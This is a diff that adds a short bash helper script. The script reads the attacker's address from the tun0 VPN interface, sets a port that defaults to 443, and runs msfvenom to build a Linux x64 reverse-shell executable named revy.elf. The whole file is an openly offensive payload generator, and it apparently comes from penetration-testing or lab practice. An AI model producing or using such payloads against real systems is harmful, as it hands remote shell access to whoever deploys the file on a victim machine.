@@ -1,0 +1,6 @@
+#!/bin/bash
+lhost=${1:-$(ip a show tun0 | awk '/inet / {print $2}' | cut -d / -f 1)}
+lport=${2:-"443"}
+
+echo "Creating revy.elf for listener at $lhost:$lport..."
+msfvenom -p linux/x64/shell_reverse_tcp LHOST="$lhost" LPORT="$lport" -f elf -o revy.elf
